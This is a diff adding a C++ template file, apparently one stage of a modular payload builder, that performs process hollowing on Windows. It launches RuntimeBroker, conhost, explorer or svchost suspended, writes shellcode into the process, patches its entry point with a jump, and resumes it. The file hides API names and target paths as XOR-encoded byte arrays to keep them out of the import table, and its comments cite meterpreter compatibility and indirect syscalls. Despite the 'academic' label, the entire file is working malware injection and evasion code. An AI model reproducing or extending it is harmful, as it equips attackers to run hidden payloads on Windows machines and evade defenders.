@@ -1,0 +1,291 @@
+// Slot 4: Process Hollowing (Shellcode Variant - Academic Implementation)
+// Create suspended process -> unmap original PE -> inject shellcode -> resume
+// Memory ops routed through ctx-> primitives; NT APIs via ctx->nt_unmap_view /
+// ctx->nt_query_info_process (Slot 3 may override with indirect syscalls).
+// Academic Note: Demonstrates suspended process space reuse; full PE section mapping deferred.
+
+#ifndef NTSTATUS
+typedef LONG NTSTATUS;
+#endif
+#ifndef NTAPI
+#define NTAPI __stdcall
+#endif
+
+typedef NTSTATUS(NTAPI* pNtUnmapViewOfSection)(HANDLE, PVOID);
+typedef NTSTATUS(NTAPI* pNtQueryInformationProcess)(HANDLE, DWORD, PVOID, ULONG, PULONG);
+
+// get_process_id is defined in common_utils.cpp.j2 (included in base_slot_template.cpp.j2)
+
+void run_stage_4(PayloadContext* ctx) {
+    // Note: target_process default = RuntimeBroker.exe (Win11 always-running, non-PPL, safe for loop test)
+    // User can override via {{ target_process }} Jinja2 variable to test against other processes.
+    DBG("[STAGE_4: Suspended Process Shellcode Injection (Hollowing-style)]\n");
+
+#if HAS_SHELLCODE
+    if (!ctx->ready) {
+        DBG("[DEBUG] Shellcode not ready from Slot 1\n");
+        return;
+    }
+    unsigned char* shellcode = ctx->shellcode;
+    size_t shellcode_size = ctx->shellcode_size;
+
+    // Resolve sensitive APIs dynamically (no IAT entries):
+    // kernel32!CreateProcessA / ResumeThread / TerminateProcess / GetSystemDirectoryA
+    typedef BOOL (WINAPI* pfn_cpa)(LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCSTR, LPSTARTUPINFOA, LPPROCESS_INFORMATION);
+    typedef DWORD (WINAPI* pfn_rest)(HANDLE);
+    typedef BOOL (WINAPI* pfn_tpro)(HANDLE, UINT);
+    typedef UINT (WINAPI* pfn_gsda)(LPSTR, UINT);
+    const unsigned char enc_k32[]   = { 0x30, 0x3e, 0x29, 0x35, 0x3e, 0x37, 0x68, 0x69, 0x75, 0x3f, 0x37, 0x37 };
+    const unsigned char enc_cpa[]   = { 0x18, 0x29, 0x3e, 0x3a, 0x2f, 0x3e, 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28, 0x1a };
+    const unsigned char enc_rest[]  = { 0x09, 0x3e, 0x28, 0x2e, 0x36, 0x3e, 0x0f, 0x33, 0x29, 0x3e, 0x3a, 0x3f };
+    const unsigned char enc_tpro[]  = { 0x0f, 0x3e, 0x29, 0x36, 0x32, 0x35, 0x3a, 0x2f, 0x3e, 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28 };
+    const unsigned char enc_gsda[]  = { 0x1c, 0x3e, 0x2f, 0x08, 0x22, 0x28, 0x2f, 0x3e, 0x36, 0x1f, 0x32, 0x29, 0x3e, 0x38, 0x2f, 0x34, 0x29, 0x22, 0x1a };
+    HMODULE hK32 = resolve_module_handle(enc_k32, sizeof(enc_k32));
+    pfn_cpa   fnCreateProcess = (pfn_cpa)resolve_api_from_module(hK32, enc_cpa,   sizeof(enc_cpa));
+    pfn_rest  fnResume        = (pfn_rest)resolve_api_from_module(hK32, enc_rest,  sizeof(enc_rest));
+    pfn_tpro  fnTerminate     = (pfn_tpro)resolve_api_from_module(hK32, enc_tpro,  sizeof(enc_tpro));
+    pfn_gsda  fnGetSysDir     = (pfn_gsda)resolve_api_from_module(hK32, enc_gsda,  sizeof(enc_gsda));
+    if (!fnCreateProcess || !fnResume) {
+        DBG("[DEBUG] API resolution failed\n");
+        return;
+    }
+    #define TerminateProcess_fn(h, c) (fnTerminate ? fnTerminate((h), (c)) : (TerminateProcess((h), (c))))
+    #define GetSystemDirectoryA_fn(b, n) (fnGetSysDir ? fnGetSysDir((b), (n)) : (GetSystemDirectoryA((b), (n))))
+
+    STARTUPINFOA si = {sizeof(si)};
+    PROCESS_INFORMATION pi;
+
+    // Create suspended process with fallback list
+    const char* target_cfg = "{{ target_process }}";
+    char proc_name[MAX_PATH];
+    if (target_cfg && target_cfg[0] != '\0' && target_cfg[0] != '{') {
+        strncpy(proc_name, target_cfg, sizeof(proc_name) - 5);
+        proc_name[sizeof(proc_name) - 5] = '\0';
+    } else {
+        // "RuntimeBroker.exe" - Key 0x5B
+        const unsigned char enc_rt[] = { 0x09, 0x2e, 0x35, 0x2f, 0x32, 0x36, 0x3e, 0x19, 0x29, 0x34, 0x30, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e };
+        decode_str_simple(proc_name, enc_rt, sizeof(enc_rt), 0x5B);
+    }
+    if (!strstr(proc_name, ".exe") && !strstr(proc_name, ".EXE")) {
+        strcat(proc_name, ".exe");
+    }
+
+    char target_full[MAX_PATH];
+    if (strchr(proc_name, '\\') || strchr(proc_name, '/')) {
+        strncpy(target_full, proc_name, sizeof(target_full) - 1);
+        target_full[sizeof(target_full) - 1] = '\0';
+    } else {
+        char sysDir[MAX_PATH];
+        GetSystemDirectoryA_fn(sysDir, sizeof(sysDir) - 1);
+        _snprintf(target_full, sizeof(target_full) - 1, "%s\\%s", sysDir, proc_name);
+        target_full[sizeof(target_full) - 1] = '\0';
+    }
+
+    // Fallback process paths - XOR 0x5B encoded (Bảng D)
+    static const unsigned char enc_p_rtbroker[] = { 0x18, 0x61, 0x07, 0x0c, 0x32, 0x35, 0x3f, 0x34, 0x2c, 0x28, 0x07, 0x08, 0x22, 0x28, 0x2f, 0x3e, 0x36, 0x68, 0x69, 0x07, 0x09, 0x2e, 0x35, 0x2f, 0x32, 0x36, 0x3e, 0x19, 0x29, 0x34, 0x30, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e };
+    static const unsigned char enc_p_conhost[]  = { 0x18, 0x61, 0x07, 0x0c, 0x32, 0x35, 0x3f, 0x34, 0x2c, 0x28, 0x07, 0x08, 0x22, 0x28, 0x2f, 0x3e, 0x36, 0x68, 0x69, 0x07, 0x38, 0x34, 0x35, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e };
+    static const unsigned char enc_p_explorer[] = { 0x18, 0x61, 0x07, 0x0c, 0x32, 0x35, 0x3f, 0x34, 0x2c, 0x28, 0x07, 0x3e, 0x23, 0x2b, 0x37, 0x34, 0x29, 0x3e, 0x29, 0x75, 0x3e, 0x23, 0x3e };
+    static const unsigned char enc_p_svchost[]  = { 0x18, 0x61, 0x07, 0x0c, 0x32, 0x35, 0x3f, 0x34, 0x2c, 0x28, 0x07, 0x08, 0x22, 0x28, 0x2f, 0x3e, 0x36, 0x68, 0x69, 0x07, 0x28, 0x2d, 0x38, 0x33, 0x34, 0x28, 0x2f, 0x75, 0x3e, 0x23, 0x3e };
+    static char path_buf[4][MAX_PATH];
+    decode_str_simple(path_buf[0], enc_p_rtbroker, sizeof(enc_p_rtbroker), 0x5B);
+    decode_str_simple(path_buf[1], enc_p_conhost,  sizeof(enc_p_conhost),  0x5B);
+    decode_str_simple(path_buf[2], enc_p_explorer, sizeof(enc_p_explorer), 0x5B);
+    decode_str_simple(path_buf[3], enc_p_svchost,  sizeof(enc_p_svchost),  0x5B);
+
+    const char* candidates[5];
+    int num_candidates = 0;
+    candidates[num_candidates++] = target_full;
+    candidates[num_candidates++] = path_buf[0];
+    candidates[num_candidates++] = path_buf[1];
+    candidates[num_candidates++] = path_buf[2];
+    candidates[num_candidates++] = path_buf[3];
+
+    BOOL created = FALSE;
+    for (int i = 0; i < num_candidates; i++) {
+        if (GetFileAttributesA(candidates[i]) == INVALID_FILE_ATTRIBUTES) {
+            DBG("[DEBUG] Candidate not found: %s\n", candidates[i]);
+            continue;
+        }
+
+        char cmdline[MAX_PATH];
+        strncpy(cmdline, candidates[i], sizeof(cmdline) - 1);
+        cmdline[sizeof(cmdline) - 1] = '\0';
+
+        if (fnCreateProcess(NULL, cmdline, NULL, NULL, FALSE, CREATE_SUSPENDED, NULL, NULL, &si, &pi)) {
+            DBG("[DEBUG] Suspended process created: %s (PID: %lu)\n", candidates[i], pi.dwProcessId);
+            created = TRUE;
+            break;
+        } else {
+            DBG("[DEBUG] CreateProcess failed for %s: %lu\n", candidates[i], GetLastError());
+        }
+    }
+
+    if (!created) {
+        DBG("[DEBUG] CreateProcess failed for all candidates\n");
+        return;
+    }
+
+    DBG("[DEBUG] Suspended process created (PID: %lu)\n", pi.dwProcessId);
+
+    // NT APIs via ctx primitives (default: ntdll direct; Slot 3 may override)
+    pNtQueryInformationProcess NtQueryInformationProcess = (pNtQueryInformationProcess)ctx->nt_query_info_process;
+    pNtUnmapViewOfSection NtUnmapViewOfSection = (pNtUnmapViewOfSection)ctx->nt_unmap_view;
+    if (!NtQueryInformationProcess || !NtUnmapViewOfSection) {
+        DBG("[DEBUG] Failed to resolve NT primitives from ctx\n");
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+
+    // Get PEB and ImageBase
+    PROCESS_BASIC_INFORMATION pbi;
+    DWORD returnLength;
+    NTSTATUS status = NtQueryInformationProcess(pi.hProcess, ProcessBasicInformation, &pbi, sizeof(pbi), &returnLength);
+    if (status != 0) {
+        DBG("[DEBUG] NtQueryInformationProcess failed: 0x%lx\n", status);
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+
+    // Check runtime target bitness (Wow64 vs Native x64) to select exact PEB offset
+    BOOL isTargetWow64 = FALSE;
+    if (!IsWow64Process(pi.hProcess, &isTargetWow64)) {
+        DBG("[DEBUG] IsWow64Process failed: %lu\n", GetLastError());
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+
+    SIZE_T pebImageBaseOffset = 0x10;
+#ifdef _WIN64
+    if (isTargetWow64) {
+        DBG("[DEBUG] x64 payload cannot hollow Wow64 target process - aborting cleanly\n");
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+    pebImageBaseOffset = 0x10;   // Native x64 target only
+#else
+    if (!isTargetWow64) {
+        DBG("[DEBUG] x86 payload cannot hollow x64 target process - aborting cleanly\n");
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+    pebImageBaseOffset = 0x08;   // Wow64 target
+#endif
+
+    PVOID imageBase = NULL;
+    if (!ctx->read_buffer(pi.hProcess, (PBYTE)pbi.PebBaseAddress + pebImageBaseOffset, &imageBase, sizeof(PVOID)) || imageBase == NULL) {
+        DBG("[DEBUG] Failed to read valid ImageBase from PEB (base=%p)\n", imageBase);
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+    DBG("[DEBUG] ImageBase: %p\n", (LPVOID)imageBase);
+
+    // Entry-point patching variant:
+    // The suspended initial thread has NOT run the loader yet - only ntdll is
+    // mapped, kernel32/kernelbase are still unloaded. Unmapping the image or
+    // pointing RIP straight at shellcode skips LdrpInitializeProcess entirely,
+    // so payloads that resolve kernel32 (e.g. meterpreter) crash with
+    // 0xc0000005. Instead we keep the original image intact and overwrite the
+    // AddressOfEntryPoint code with a jump to our shellcode. On resume the
+    // loader initialises normally (imports resolved, kernel32 loaded) and only
+    // then reaches the patched entry -> shellcode runs in a fully initialised
+    // process.
+
+    // Locate the remote entry point: imageBase + AddressOfEntryPoint RVA.
+    BYTE dosHdr[0x40];
+    if (!ctx->read_buffer(pi.hProcess, imageBase, dosHdr, sizeof(dosHdr)) ||
+        *(WORD*)dosHdr != IMAGE_DOS_SIGNATURE) {
+        DBG("[DEBUG] Failed to read remote DOS header\n");
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+    DWORD e_lfanew = *(DWORD*)(dosHdr + 0x3C);
+    DWORD entryRVA = 0;
+    if (!ctx->read_buffer(pi.hProcess, (BYTE*)imageBase + e_lfanew + 0x28, &entryRVA, sizeof(entryRVA)) ||
+        entryRVA == 0) {
+        DBG("[DEBUG] Failed to read AddressOfEntryPoint\n");
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+    LPVOID entryAddr = (BYTE*)imageBase + entryRVA;
+    DBG("[DEBUG] EntryPoint: %p (RVA 0x%lx)\n", entryAddr, entryRVA);
+
+    // Allocate shellcode region (RW -> RX) via ctx primitives
+    LPVOID remoteMemory = ctx->alloc_buffer(pi.hProcess, shellcode_size, PAGE_READWRITE);
+    if (!remoteMemory) {
+        DBG("[DEBUG] alloc_buffer failed\n");
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+    if (!ctx->write_buffer(pi.hProcess, remoteMemory, shellcode, shellcode_size)) {
+        DBG("[DEBUG] write_buffer failed: %lu\n", GetLastError());
+        if (ctx->free_buffer) ctx->free_buffer(pi.hProcess, remoteMemory);
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+    DBG("[DEBUG] Shellcode written (%zu bytes) @ %p\n", shellcode_size, remoteMemory);
+
+    DWORD oldP = 0;
+    ctx->protect_buffer(pi.hProcess, remoteMemory, shellcode_size, PAGE_EXECUTE_READ, &oldP);
+
+    // Patch entry point: jmp qword ptr [rip+0] ; dq shellcode_addr  (14 bytes)
+    BYTE jmpStub[14];
+    jmpStub[0] = 0xFF; jmpStub[1] = 0x25;
+    memset(jmpStub + 2, 0, 4);
+    memcpy(jmpStub + 6, &remoteMemory, sizeof(remoteMemory));
+
+    DWORD oldEntryP = 0;
+    if (!ctx->protect_buffer(pi.hProcess, entryAddr, sizeof(jmpStub), PAGE_EXECUTE_READWRITE, &oldEntryP)) {
+        DBG("[DEBUG] protect entry failed: %lu\n", GetLastError());
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+    if (!ctx->write_buffer(pi.hProcess, entryAddr, jmpStub, sizeof(jmpStub))) {
+        DBG("[DEBUG] entry patch write failed: %lu\n", GetLastError());
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+    ctx->protect_buffer(pi.hProcess, entryAddr, sizeof(jmpStub), oldEntryP, &oldEntryP);
+    DBG("[DEBUG] Entry point patched -> %p\n", remoteMemory);
+
+    // Resume: loader init runs first (kernel32 loads), then hits patched entry.
+    if (fnResume(pi.hThread) == (DWORD)-1) {
+        DBG("[R_FAIL:%lu]\n", GetLastError());
+        TerminateProcess_fn(pi.hProcess, 1);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+        return;
+    }
+    DBG("[DEBUG] Process resumed\n");
+    ctx->stage_4_ok = true;
+
+    CloseHandle(pi.hProcess);
+    CloseHandle(pi.hThread);
+#else
+    DBG("[STAGE_4: No shellcode to inject - pipeline smoke test mode]\n");
+    ctx->stage_4_ok = true;
+#endif
+}
